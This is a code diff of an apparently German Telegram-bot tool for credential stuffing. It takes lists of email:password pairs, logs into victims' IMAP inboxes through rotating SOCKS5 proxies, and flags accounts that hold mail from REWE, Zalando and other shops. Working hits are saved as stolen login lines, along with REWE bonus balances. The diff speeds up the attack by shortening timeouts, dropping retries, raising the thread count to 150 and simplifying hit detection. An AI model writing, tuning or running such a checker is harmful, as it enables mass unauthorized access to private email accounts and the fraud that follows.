@@ -17,12 +17,6 @@ from email.header import decode_header
 from concurrent.futures import ThreadPoolExecutor
 from fastapi import FastAPI, Request
 
-try:
-    from pypdf import PdfReader
-    PDF_OK = True
-except ImportError:
-    PDF_OK = False
-
 # ==========================================
 # DEINE DATEN
 # ==========================================
@@ -105,9 +99,6 @@ FIXED_SERVERS = {
     "alice.de": "imap.alice-dsl.net", "o2mail.de": "imap.alice-dsl.net"
 }
 
-# ==========================================
-# DEINE WUNSCH-SHOPS (Exakte Absender)
-# ==========================================
 MODES = {
     "rewe": {"name": "REWE eBon", "icon": "🛒", "target": "ebon@mailing.rewe.de", "type": "rewe"},
     "zalando": {"name": "Zalando", "icon": "🛍️", "target": "service@zalando.de", "type": "order"},
@@ -171,7 +162,7 @@ def make_bar(pct):
     return "🟩" * filled + "⬜️" * (10 - filled)
 
 # ==========================================
-# CHECK LOGIK
+# CHECK LOGIK (Ohne Score, pure Hit-Erkennung)
 # ==========================================
 def get_imap_server(e):
     try: d = e.split("@", 1)[1].lower()
@@ -184,63 +175,12 @@ def decode_str(s):
         return "".join(p.decode(enc or "utf-8", errors="ignore") if isinstance(p, bytes) else p for p, enc in parts)
     except: return str(s or "")
 
-def get_body_and_pdfs(msg):
-    text, pdfs = "", []
-    try:
-        if msg.is_multipart():
-            for part in msg.walk():
-                ct = part.get_content_type()
-                fn = part.get_filename()
-                if ct in ("text/plain", "text/html"):
-                    try: text += part.get_payload(decode=True).decode("utf-8", errors="ignore") + "\n"
-                    except: pass
-                elif fn and fn.lower().endswith(".pdf"):
-                    try: pdfs.append(part.get_payload(decode=True))
-                    except: pass
-        else:
-            try: text = msg.get_payload(decode=True).decode("utf-8", errors="ignore")
-            except: pass
-    except: pass
-    return text, pdfs
-
-def clean_html(text):
-    if not text: return ""
-    t = re.sub(r"<[^>]+>", " ", text)
-    t = t.replace("&nbsp;", " ").replace("&euro;", "EUR").replace("\u00a0", " ")
-    return re.sub(r"\s+", " ", t).strip()
-
 def analyze_rewe(full_text):
     m = re.search(r"(?:Aktuelles\s+)?Bonus[\s\-]?Guthaben[:\s]*(?:EUR)?\s*([0-9]{1,6}[.,][0-9]{2})", full_text, re.I)
     if m: return f"{float(m.group(1).replace(',', '.')):.2f} EUR"
     return None
 
-def analyze_order_smart(full_text):
-    text = full_text.lower()
-    spam_words = ["newsletter", "abmelden", "unsubscribe", "rabatt auf", "nur für kurze zeit", "jetzt entdecken"]
-    if any(w in text for w in spam_words) and "bestell" not in text: return None
-    score = 0
-    if "bestell" in text or "order" in text: score += 2
-    if "rechnung" in text or "invoice" in text: score += 2
-    if "versand" in text or "lieferung" in text: score += 1
-    if "bezahlt" in text or "zahlung" in text: score += 2
-    amount = None
-    m = re.search(r"([0-9]{1,3}[.,][0-9]{2})\s*EUR", full_text)
-    if m: amount = m.group(1) + " EUR"
-    if score >= 3: return amount if amount else "Bestellung gefunden"
-    return None
-
-def analyze_delivery(full_text):
-    text = full_text.lower()
-    pay_method = "Unbekannt"
-    if "bar" in text or "cash" in text: pay_method = "Bar"
-    elif "paypal" in text: pay_method = "PayPal"
-    elif "kreditkarte" in text or "visa" in text or "mastercard" in text: pay_method = "Karte"
-    amt_match = re.search(r"([0-9]{1,3}[.,][0-9]{2})\s*EUR", full_text)
-    amt = amt_match.group(1) + " EUR" if amt_match else ""
-    if "bestell" in text or "order" in text or "lieferung" in text: return f"{amt} ({pay_method})"
-    return None
-
-def check_account(e, p, mode_key, retries=2):
+def check_account(e, p, mode_key, retries=1):
     config = MODES[mode_key]
     server = get_imap_server(e)
     if not server: return e, p, False, "Unsupported", None
@@ -252,22 +192,21 @@ def check_account(e, p, mode_key, retries=2):
                 ip, port = proxy
                 sock = socks.socksocket()
                 sock.set_proxy(socks.SOCKS5, ip, port)
-                sock.settimeout(15)
+                sock.settimeout(5) # TURBO
                 sock.connect((server, 993))
                 
                 imap = imaplib.IMAP4_SSL(server)
                 imap.sock = sock
                 imap.file = sock.makefile('rb')
             else:
-                imap = imaplib.IMAP4_SSL(server, timeout=15)
+                imap = imaplib.IMAP4_SSL(server, timeout=5) # TURBO
                 
             imap.login(e, p)
             imap.select("inbox")
             break
         except imaplib.IMAP4.error: return e, p, False, "Bad Login", None
         except Exception:
-            if attempt == retries - 1: return e, p, False, "Server Block/Timeout", None
-            time.sleep(1)
+            return e, p, False, "Server Block/Timeout", None
 
     check_list = [mode_key] if config["name"] != "ALLES" else list(MODES.keys())[:-1]
     for m_key in check_list:
@@ -275,23 +214,24 @@ def check_account(e, p, mode_key, retries=2):
         try:
             status, messages = imap.search(None, f'(FROM "{cfg["target"]}")')
             if status == "OK" and messages[0]:
-                latest_id = messages[0].split()[-1]
-                status, msg_data = imap.fetch(latest_id, '(RFC822)')
-                for response_part in msg_data:
-                    if isinstance(response_part, tuple):
-                        msg = email.message_from_bytes(response_part[1])
-                        body, pdfs = get_body_and_pdfs(msg)
-                        full_text = clean_html(body)
-                        val = None
-                        if cfg["type"] == "rewe": val = analyze_rewe(full_text)
-                        elif cfg["type"] == "order": val = analyze_order_smart(full_text)
-                        elif cfg["type"] == "delivery": val = analyze_delivery(full_text)
-                        elif cfg["type"] == "receipt": val = analyze_order_smart(full_text)
-                        elif cfg["type"] == "subscription": val = analyze_order_smart(full_text)
-                        if val:
-                            try: imap.logout()
-                            except: pass
-                            return e, p, True, val, cfg["name"]
+                # Wenn die Mail existiert, ist es ein Hit. Kein Scoring mehr.
+                if cfg["type"] == "rewe":
+                    latest_id = messages[0].split()[-1]
+                    status, msg_data = imap.fetch(latest_id, '(RFC822)')
+                    val = "Bonus gefunden"
+                    for response_part in msg_data:
+                        if isinstance(response_part, tuple):
+                            msg = email.message_from_bytes(response_part[1])
+                            body = msg.get_payload(decode=True).decode("utf-8", errors="ignore")
+                            r_val = analyze_rewe(body)
+                            if r_val: val = r_val
+                    try: imap.logout()
+                    except: pass
+                    return e, p, True, val, cfg["name"]
+                else:
+                    try: imap.logout()
+                    except: pass
+                    return e, p, True, "Registriert", cfg["name"]
         except: pass
     try: imap.logout()
     except: pass
@@ -303,7 +243,7 @@ def check_account(e, p, mode_key, retries=2):
 ACTIVE_JOBS = {}
 
 def run_job(job_id, tg_id, mode, accounts, status_msg_id):
-    ACTIVE_JOBS[job_id] = {"stop": False, "stats": {"checked": 0, "hits": 0, "money": 0.0, "errors": 0}, "start_time": time.time()}
+    ACTIVE_JOBS[job_id] = {"stop": False, "stats": {"checked": 0, "hits": 0, "errors": 0}, "start_time": time.time()}
     hits_file = f"hits_{job_id}_{mode}.txt"
     
     with open(hits_file, "w", encoding="utf-8") as f:
@@ -320,12 +260,6 @@ def run_job(job_id, tg_id, mode, accounts, status_msg_id):
             ACTIVE_JOBS[job_id]["stats"]["checked"] += 1
             if hit:
                 ACTIVE_JOBS[job_id]["stats"]["hits"] += 1
-                
-                money_val = 0.0
-                m = re.search(r"([0-9]+[.,][0-9]{2})", extra)
-                if m: money_val = float(m.group(1).replace(',', '.'))
-                ACTIVE_JOBS[job_id]["stats"]["money"] += money_val
-                
                 line = f"{e}:{p} | {service.upper()} | {extra}"
                 with open(hits_file, "a", encoding="utf-8") as f: 
                     f.write(line + "\n")
@@ -336,7 +270,7 @@ def run_job(job_id, tg_id, mode, accounts, status_msg_id):
                 if extra not in ["Bad Login", "Keine Mail"]:
                     ACTIVE_JOBS[job_id]["stats"]["errors"] += 1
 
-    with ThreadPoolExecutor(max_workers=50) as ex: # 50 Threads für Proxy-Rotation
+    with ThreadPoolExecutor(max_workers=150) as ex: # TURBO: 150 Threads!
         futs = [ex.submit(worker, e, p) for e, p in accounts]
         last_update = time.time()
         
@@ -353,7 +287,6 @@ def run_job(job_id, tg_id, mode, accounts, status_msg_id):
                     "📊 <b>Ergebnis:</b>\n"
                     f"✅ <b>Checked:</b> {s['checked']:,}\n"
                     f"🎯 <b>Hits:</b> {s['hits']}\n"
-                    f"💰 <b>Money:</b> {s['money']:.2f} EUR\n"
                     f"⏱️ <b>Dauer:</b> {elapsed} Sek\n\n"
                     "📁 <i>Sende Hits-Datei...</i>"
                 )
@@ -377,7 +310,6 @@ def run_job(job_id, tg_id, mode, accounts, status_msg_id):
                     f"{bar} <b>{pct:.0f}%</b>\n\n"
                     f"✅ <b>Checked:</b> {s['checked']:,} / {len(accounts):,}\n"
                     f"🎯 <b>Hits:</b> {s['hits']}\n"
-                    f"💰 <b>Money:</b> {s['money']:.2f} EUR\n"
                     f"🛑 <b>Errors:</b> {s['errors']}"
                 )
                 kb = [[{"text": "🛑 SOFORT STOPPEN", "callback_data": f"stop_{job_id}"}]]
@@ -394,7 +326,6 @@ def run_job(job_id, tg_id, mode, accounts, status_msg_id):
             "📊 <b>Finale Stats:</b>\n"
             f"✅ <b>Checked:</b> {s['checked']:,} / {len(accounts):,}\n"
             f"🎯 <b>Hits:</b> {s['hits']}\n"
-            f"💰 <b>Money:</b> {s['money']:.2f} EUR\n"
             f"⏱️ <b>Dauer:</b> {elapsed} Sek\n\n"
             "📁 <i>Sende finale Hits-Datei...</i>"
         )
